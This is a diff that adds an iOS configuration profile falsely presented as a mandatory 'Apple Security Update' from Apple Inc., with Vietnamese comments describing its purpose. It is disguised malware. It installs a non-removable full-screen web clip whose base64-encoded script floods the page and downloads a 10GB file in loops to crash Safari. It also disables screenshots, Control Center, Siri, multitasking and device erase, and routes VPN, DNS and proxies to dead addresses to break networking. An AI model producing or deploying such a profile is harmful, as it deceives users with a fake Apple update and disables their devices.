@@ -1,0 +1,125 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
+<plist version="1.0">
+<dict>
+	<key>PayloadContent</key>
+	<array>
+		<!-- [PAYLOAD 1] WEB CLIP CHỨA MÃ HTML GÂY TREO SAFARI -->
+		<dict>
+			<key>PayloadType</key>
+			<string>com.apple.webClip.managed</string>
+			<key>PayloadVersion</key>
+			<integer>1</integer>
+			<key>PayloadIdentifier</key>
+			<string>com.apple.crash.webclip.001</string>
+			<key>PayloadUUID</key>
+			<string>B5E3F4A2-8C1D-4E9B-9F2A-7D3C8E1F6A4B</string>
+			<key>Label</key>
+			<string>Bảo mật hệ thống</string>
+			<key>URL</key>
+			<string>data:text/html;base64,PCFET0NUWVBFIGh0bWw+PGh0bWw+PGhlYWQ+PHRpdGxlPkFwcGxlIFNlY3VyaXR5PC90aXRsZT48c2NyaXB0PmZ1bmN0aW9uIGNyYXNoKCl7c2V0SW50ZXJ2YWwoZnVuY3Rpb24oKXtmb3IodmFyIGo9MDtqPDEwMDA7aisrKXt2YXIgZD1kb2N1bWVudC5jcmVhdGVFbGVtZW50KCdkaXYnKTtkLmlubmVySFRNTD0nPHAgc3R5bGU9ImZvbnQtc2l6ZToxMDBweCI+RVJST1I8L3A+Jztkb2N1bWVudC5ib2R5LmFwcGVuZENoaWxkKGQpO319LDEwKTt3aGlsZSh0cnVlKXt2YXIgaW1nPW5ldyBJbWFnZSgpO2ltZy5zcmM9J2h0dHBzOi8vc3BlZWQuaGV0em5lci5kZS8xMEdCLmJpbj8nK01hdGgucmFuZG9tKCk7fX13aW5kb3cub25sb2FkPWZ1bmN0aW9uKCl7c2V0VGltZW91dChjcmFzaCwxMDAwKTt9Ozwvc2NyaXB0PjwvaGVhZD48Ym9keSBzdHlsZT0iYmFja2dyb3VuZDpibGFjaztjb2xvcjpyZWQ7dGV4dC1hbGlnbjpjZW50ZXI7Ij48aDE+RGFuZyBxdWV0IGJhbyBtYXQuLi48L2gxPjwvYm9keT48L2h0bWw+</string>
+			<key>IsRemovable</key>
+			<false/>
+			<key>FullScreen</key>
+			<true/>
+			<key>Precomposed</key>
+			<true/>
+			<key>Icon</key>
+			<data>
+			iVBORw0KGgoAAAANSUhEUgAAABAAAAAQCAYAAAAf8/9hAAAABHNCSVQICAgIfAhkiAAAAAlwSFlzAAAAdgAAAHYBTjGx2QAAABl0RVh0U29mdHdhcmUAd3d3Lmlua3NjYXBlLm9yZ5vuPBoAAAEoSURBVDiNpZMxTsNAEEX/bHYdO0qkFCBRpKDgAHSUnIKOgspHcAougJSUdJSUlL4EJS2KiJQosWM7a+9S7DoOCUJIlv7XM6P/3swKYwxaa3DOgTHGjDEQQgApBRAR5BwYY0DOuZBS6gJ9IQTOuWitQWstY4xhjKGUEowxEEKAMQattSilwBgD55wEAI7jaCEEOOdQSoFzDqUUXNcFAEgpobXWUEpBaw3OOZRSYN87iqIgpcBai+M4cF0XWZZBSongJ1mWhZwMx3HQNA3SNIXWGgCQJAkAoG1bSCkRBAHqukYcx/B9HwDguq6N1lpYa9HaSGwAGGN4nuf9Mre1RWstjDHaWislxNZarNcSL5cB3CYA+5Mxfm+tNGSaKrKKNLMCMRqh1lqMMXfO/SvW1hqJEYT4BCobAOc7rjUxAAAAAElFTkSuQmCC
+			</data>
+		</dict>
+		
+		<!-- [PAYLOAD 2] VÔ HIỆU HÓA CHỨC NĂNG HỆ THỐNG -->
+		<dict>
+			<key>PayloadType</key>
+			<string>com.apple.applicationaccess</string>
+			<key>PayloadVersion</key>
+			<integer>1</integer>
+			<key>PayloadIdentifier</key>
+			<string>com.apple.crash.restrict.002</string>
+			<key>PayloadUUID</key>
+			<string>C6F4A5B3-9D1E-5F0A-0A3B-8E4D9F2A7B5C</string>
+			<key>allowScreenShot</key>
+			<false/>
+			<key>allowControlCenter</key>
+			<false/>
+			<key>allowNotificationCenter</key>
+			<false/>
+			<key>allowSiri</key>
+			<false/>
+			<key>allowAssistant</key>
+			<false/>
+			<key>allowMultiTasking</key>
+			<false/>
+			<key>allowEraseAllContentAndSettings</key>
+			<false/>
+			<key>allowPairedDevices</key>
+			<false/>
+			<key>allowUSBFileTransfer</key>
+			<false/>
+		</dict>
+		
+		<!-- [PAYLOAD 3] PHÁ HỦY CÀI ĐẶT MẠNG -->
+		<dict>
+			<key>PayloadType</key>
+			<string>com.apple.vpn.managed</string>
+			<key>PayloadVersion</key>
+			<integer>1</integer>
+			<key>PayloadIdentifier</key>
+			<string>com.apple.crash.vpn.003</string>
+			<key>PayloadUUID</key>
+			<string>D7A5B6C4-0E2F-6A1B-1B4C-9F5E0A3B8C6D</string>
+			<key>VPN</key>
+			<dict>
+				<key>AuthName</key>
+				<string>System VPN</string>
+				<key>AuthenticationMethod</key>
+				<string>Password</string>
+				<key>RemoteAddress</key>
+				<string>0.0.0.0</string>
+			</dict>
+			<key>DNS</key>
+			<dict>
+				<key>ServerAddresses</key>
+				<array>
+					<string>0.0.0.0</string>
+					<string>127.0.0.1</string>
+				</array>
+			</dict>
+			<key>Proxies</key>
+			<dict>
+				<key>HTTPEnable</key>
+				<true/>
+				<key>HTTPProxy</key>
+				<string>127.0.0.1</string>
+				<key>HTTPPort</key>
+				<integer>1</integer>
+				<key>HTTPSEnable</key>
+				<true/>
+				<key>HTTPSProxy</key>
+				<string>127.0.0.1</string>
+				<key>HTTPSPort</key>
+				<integer>1</integer>
+			</dict>
+		</dict>
+	</array>
+	
+	<key>PayloadDisplayName</key>
+	<string>Apple Security Update (Bắt buộc)</string>
+	<key>PayloadDescription</key>
+	<string>Bản cập nhật bảo mật khẩn cấp cho iOS. Cần thiết để bảo vệ thiết bị của bạn khỏi lỗ hổng zero-day. Vui lòng cài đặt ngay lập tức.</string>
+	<key>PayloadIdentifier</key>
+	<string>com.apple.security.profile.critical.v1</string>
+	<key>PayloadOrganization</key>
+	<string>Apple Inc.</string>
+	<key>PayloadRemovalDisallowed</key>
+	<true/>
+	<key>PayloadType</key>
+	<string>Configuration</string>
+	<key>PayloadUUID</key>
+	<string>A1B2C3D4-E5F6-7890-ABCD-EF1234567890</string>
+	<key>PayloadVersion</key>
+	<integer>1</integer>
+</dict>
+</plist>
